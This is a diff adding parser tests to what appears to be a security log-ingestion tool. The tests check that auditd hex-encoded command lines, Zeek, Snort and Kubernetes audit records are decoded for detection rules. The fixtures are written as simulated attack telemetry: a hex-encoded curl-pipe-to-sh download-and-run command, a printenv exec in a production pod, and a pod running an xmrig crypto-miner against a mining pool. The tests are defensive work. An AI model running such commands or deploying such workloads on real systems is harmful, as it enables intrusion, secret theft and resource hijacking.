@@ -226,5 +226,40 @@ const dupP = P(dupLine);
 const dupN: any = normalizeParsedLine(dupP, undefined, dupLine);
 ok(dupP.fields?.filePath && dupN?.labels?.filePath === undefined, `a CEF filePath is in its column and not also a label  [${dupN?.labels?.filePath}]`);
 
+// ── A command line auditd wrote in hex is readable by the rules ─────────────
+// auditd hex-encodes any argument holding a space or a quote. The decoded
+// command reached a field, but rules read the message, and the message kept the
+// hex — so `bash -c "<anything>"` matched no command-line rule at all.
+{
+  const hexLine = 'type=EXECVE msg=audit(1782990000.123:4422): argc=3 a0="bash" a1="-c" a2=6375726C202D7320687474703A2F2F3139382E35312E3130302E37372F782E7368207C207368';
+  const hp = P(hexLine);
+  ok(/cmd=bash -c curl -s http:\/\/198\.51\.100\.77\/x\.sh \| sh/.test(String(hp.message)), `a hex-encoded auditd argument is decoded into the message  [${String(hp.message).slice(-70)}]`);
+  const plain = P('type=EXECVE msg=audit(1782990000.123:4423): argc=2 a0="ls" a1="-la"');
+  ok(!/cmd=/.test(String(plain.message)), "an auditd command line already readable is not written twice");
+}
+
+// ── Network sensors and the cluster say what the record is about ────────────
+// Each of these reached a parser and came out as endpoints only: the agent that
+// made the request, how long the session lasted, what kind of file crossed the
+// wire, what an exec ran and which image a pod runs were all in the record and
+// in no rule's reach.
+{
+  const zh = P("{\"ts\": 1782990000.123456, \"uid\": \"CHhAvVGS1DHFjwGM9\", \"id.orig_h\": \"10.20.4.14\", \"id.orig_p\": 51234, \"id.resp_h\": \"198.51.100.77\", \"id.resp_p\": 80, \"trans_depth\": 1, \"method\": \"GET\", \"host\": \"shop.corp.example\", \"uri\": \"/admin/config.php\", \"version\": \"1.1\", \"user_agent\": \"python-requests/2.31.0\", \"request_body_len\": 0, \"response_body_len\": 512, \"status_code\": 200, \"status_msg\": \"OK\", \"tags\": []}");
+  ok(/^Zeek \[http\]/.test(String(zh.message)) && /ua="python-requests\/2\.31\.0"/.test(String(zh.message)) && /uri=\/admin\/config\.php/.test(String(zh.message)) && !/proto= /.test(String(zh.message)),
+    `Zeek http (JSON) carries the request and its user agent  [${String(zh.message).slice(0, 160)}]`);
+  const zc = P("{\"ts\": 1782990000.123456, \"uid\": \"CHhAvVGS1DHFjwGM9\", \"id.orig_h\": \"10.20.4.14\", \"id.orig_p\": 51234, \"id.resp_h\": \"198.51.100.77\", \"id.resp_p\": 443, \"proto\": \"tcp\", \"service\": \"ssl\", \"duration\": 86412.551204, \"orig_bytes\": 48213, \"resp_bytes\": 91022, \"conn_state\": \"SF\", \"local_orig\": true, \"local_resp\": false, \"missed_bytes\": 0, \"history\": \"ShADadFf\", \"orig_pkts\": 812, \"orig_ip_bytes\": 90437, \"resp_pkts\": 790, \"resp_ip_bytes\": 132102}");
+  ok(/proto=tcp state=SF duration=86412\.551204/.test(String(zc.message)), `Zeek conn (JSON) carries how long the session lasted  [${String(zc.message).slice(0, 160)}]`);
+  const zf = P("{\"ts\": 1782990000.123456, \"fuid\": \"Fa1b2c3d4e5\", \"tx_hosts\": [\"198.51.100.77\"], \"rx_hosts\": [\"10.20.4.14\"], \"conn_uids\": [\"CHhAvVGS1DHFjwGM9\"], \"source\": \"HTTP\", \"depth\": 0, \"analyzers\": [\"PE\", \"SHA256\"], \"mime_type\": \"application/x-dosexec\", \"filename\": \"upd.exe\", \"duration\": 0.41, \"is_orig\": false, \"seen_bytes\": 482304, \"total_bytes\": 482304, \"missing_bytes\": 0, \"overflow_bytes\": 0, \"timedout\": false, \"sha256\": \"9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08\"}");
+  ok(zf.source === "zeek" && /mime=application\/x-dosexec/.test(String(zf.message)) && zf.sourceIp === "198.51.100.77" && zf.destinationIp === "10.20.4.14" && zf.fields?.fileName === "upd.exe",
+    `Zeek files.log is read as Zeek, with the file type, sender and receiver  [${zf.source}/${zf.sourceIp}>${zf.destinationIp}]`);
+  const sn = P("07/02-10:00:00.123456  [**] [122:1:1] (portscan) TCP Portscan [**] [Classification: Attempted Information Leak] [Priority: 2] {PROTO:255} 198.51.100.77 -> 10.20.4.7");
+  ok(sn.source === "snort" && sn.sourceIp === "198.51.100.77" && sn.destinationIp === "10.20.4.7" && /TCP Portscan/.test(String(sn.message)),
+    `a Snort portscan alert ({PROTO:255}) is read as a Snort alert  [${sn.source}/${sn.sourceIp}]`);
+  const ke = P("{\"kind\": \"Event\", \"apiVersion\": \"audit.k8s.io/v1\", \"level\": \"Metadata\", \"auditID\": \"c0c9\", \"stage\": \"ResponseStarted\", \"requestURI\": \"/api/v1/namespaces/production/pods/payments-7d9f/exec?command=printenv&container=app&stdout=true\", \"verb\": \"create\", \"user\": {\"username\": \"lchen@corp.example\", \"groups\": [\"system:authenticated\"]}, \"sourceIPs\": [\"10.20.4.14\"], \"userAgent\": \"kubectl/v1.29.2 (linux/amd64)\", \"objectRef\": {\"resource\": \"pods\", \"namespace\": \"production\", \"name\": \"payments-7d9f\", \"apiVersion\": \"v1\", \"subresource\": \"exec\"}, \"responseStatus\": {\"metadata\": {}, \"code\": 101}, \"requestReceivedTimestamp\": \"2026-07-02T10:00:00.123456Z\", \"stageTimestamp\": \"2026-07-02T10:00:00.223456Z\"}");
+  ok(/command="printenv"/.test(String(ke.message)), `a k8s exec names the command it ran  [${String(ke.message).slice(-60)}]`);
+  const ki = P("{\"kind\": \"Event\", \"apiVersion\": \"audit.k8s.io/v1\", \"level\": \"Request\", \"auditID\": \"c0ca\", \"stage\": \"ResponseComplete\", \"requestURI\": \"/api/v1/namespaces/default/pods\", \"verb\": \"create\", \"user\": {\"username\": \"system:serviceaccount:default:ci\", \"groups\": [\"system:serviceaccounts\"]}, \"sourceIPs\": [\"10.20.4.14\"], \"userAgent\": \"kubectl/v1.29.2 (linux/amd64)\", \"objectRef\": {\"resource\": \"pods\", \"namespace\": \"default\", \"name\": \"worker-x\", \"apiVersion\": \"v1\"}, \"responseStatus\": {\"metadata\": {}, \"code\": 201}, \"requestObject\": {\"kind\": \"Pod\", \"metadata\": {\"name\": \"worker-x\"}, \"spec\": {\"containers\": [{\"name\": \"w\", \"image\": \"docker.io/xmrig/xmrig:6.21.0\", \"args\": [\"-o\", \"pool.example.net:3333\"]}]}}, \"requestReceivedTimestamp\": \"2026-07-02T10:00:00.123456Z\", \"stageTimestamp\": \"2026-07-02T10:00:00.223456Z\"}");
+  ok(/image=docker\.io\/xmrig\/xmrig:6\.21\.0/.test(String(ki.message)), `a k8s workload create names its image  [${String(ki.message).slice(-60)}]`);
+}
+
 console.log(`\n  vendor-records-are-read-in-the-form-the-vendor-sends: ${passed} passed, ${failed} failed`);
 process.exit(failed ? 1 : 0);
